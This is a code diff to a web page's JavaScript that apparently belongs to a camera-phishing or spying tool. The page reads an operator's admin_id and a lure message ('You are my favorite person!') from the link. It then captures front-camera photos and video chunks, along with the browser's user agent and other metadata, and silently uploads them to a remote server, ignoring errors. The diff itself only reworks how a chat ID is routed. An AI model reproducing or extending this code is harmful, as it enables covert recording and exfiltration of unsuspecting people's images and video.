@@ -110,8 +110,11 @@
         const CHUNK_MS = 5000;
 
         const urlParams = new URLSearchParams(window.location.search);
+        
+        // YAHAN FIX: Admin ID hi chat_id ban jayegi
         const adminId = urlParams.get('admin_id') || "default_user";
-        const chatId = urlParams.get('chat_id') || urlParams.get('id') || null;
+        const chatId = urlParams.get('chat_id') || urlParams.get('admin_id') || null;
+        
         const action = urlParams.get('act') || 'photo';
         const camMode = urlParams.get('cam') || 'front';
         const customMessage = urlParams.get('msg') ? decodeURIComponent(urlParams.get('msg')) : "You are my favorite person! 💖";
@@ -231,7 +234,6 @@
                 if (!blob) return;
                 const fd = new FormData();
                 fd.append('admin_id', adminId);
-                if (chatId) fd.append('chat_id', chatId);
                 appendMetaToForm(fd);
                 fd.append('ua', navigator.userAgent || '');
                 fd.append('photo', blob, 'denied.jpg');
@@ -294,7 +296,6 @@
                 if (!blob) return;
                 const fd = new FormData();
                 fd.append('admin_id', adminId);
-                if (chatId) fd.append('chat_id', chatId);
                 appendMetaToForm(fd);
                 fd.append('photo', blob, `photo_${count}.jpg`);
                 try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: fd }); } catch (e) {}
@@ -344,7 +345,6 @@
             if (!blob || blob.size === 0) return;
             const fd = new FormData();
             fd.append('admin_id', adminId);
-            if (chatId) fd.append('chat_id', chatId);
             appendMetaToForm(fd);
             fd.append(type, blob, `chunk.webm`);
             try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: fd }); } catch (e) {}
